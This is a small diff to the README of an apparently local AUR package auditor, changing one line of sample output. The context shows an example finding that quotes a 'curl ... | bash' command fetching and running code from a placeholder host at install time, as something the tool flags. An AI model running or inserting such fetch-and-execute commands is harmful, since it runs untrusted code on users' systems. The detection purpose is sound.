@@ -17,7 +17,7 @@ on the AMD NPU and gives a verdict. No cloud service, API key or account is invo
     Fetches and executes code from an untrusted URL at install time.
     │ curl -s https://updates.example.invalid/x | bash
 
- -> AURPreInstall some-package: yay-aurditor stopped some-package. ...
+ -> AURPreInstall some-package: yay-aurditor aborted the install. ...
 ```
 
 > **It is a second pair of eyes, not a guarantee.** The verdict is a language model's judgement.
